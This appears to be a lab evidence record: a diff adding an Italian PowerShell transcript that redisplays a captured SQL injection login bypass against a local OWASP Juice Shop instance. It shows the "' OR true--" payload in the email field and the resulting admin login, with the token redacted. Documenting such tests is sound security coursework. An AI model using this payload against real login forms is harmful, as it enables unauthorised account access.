@@ -1,0 +1,50 @@
+﻿**********************
+Inizio trascrizione Windows PowerShell
+Ora di inizio: 20261016105439
+Nome utente: PC-DESKTOP\leona
+Esegui come utente: PC-DESKTOP\leona
+Nome configurazione: 
+Computer PC-DESKTOP (Microsoft Windows NT 10.0.26300.0)
+Applicazione host: C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe -NoLogo -NoProfile -NoExit -ExecutionPolicy Bypass -File C:\Cybersecurity-Project\02_Setup_Ambiente\mostra_prova_3_sqli_tracce_2026-10-16.ps1
+ID processo: 10044
+PSVersion: 5.1.26100.9549
+PSEdition: Desktop
+PSCompatibleVersions: 1.0, 2.0, 3.0, 4.0, 5.0, 5.1.26100.9549
+BuildVersion: 10.0.26100.9549
+CLRVersion: 4.0.30319.42000
+WSManStackVersion: 3.0
+PSRemotingProtocolVersion: 2.3
+SerializationVersion: 1.1.0.1
+**********************
+PROVA 3/4 - SQL INJECTION: TRACCE BROWSER DEL 15/10
+Visualizzazione locale: 2026-10-16 10:54:39 +02:00
+Nessun nuovo POST: le due tracce seguenti sono solo lette da file.
+La copia della richiesta oscura anche il valore di prova nel campo password.
+
+> Get-Content MAN-001-ui-login.request.display.redacted.txt
+Derived display copy for the 16 Oct terminal screenshot; source: MAN-001-ui-login.request.txt (browser capture, 15 Oct). The dummy password input is additionally obscured here. No new HTTP request was sent.
+POST http://127.0.0.1:3000/rest/user/login HTTP/1.1
+Accept: application/json, text/plain, */*
+Content-Type: application/json
+Referer: http://127.0.0.1:3000/
+User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/155.0.0.0 Safari/537.36
+
+{"email": "' OR true--", "password": "[REDACTED_TEST_INPUT]"}
+
+> Get-Content MAN-001-ui-login.response.redacted.txt
+Captured from the UI login via browser CDP; token redacted
+HTTP/1.1 200 OK
+Content-Length: 784
+Content-Type: application/json; charset=utf-8
+Date: Thu, 15 Oct 2026 13:26:53 GMT
+X-Content-Type-Options: nosniff
+X-Frame-Options: SAMEORIGIN
+
+{"authentication": {"token": "[REDACTED]", "bid": 1, "umail": "admin@juice-sh.op"}}
+
+Fine prova 3. Finestra lasciata aperta per lo screenshot.
+Content-Length si riferisce alla risposta originale, prima dell oscuramento.
+**********************
+Fine trascrizione Windows PowerShell
+Ora di fine: 20261016105439
+**********************
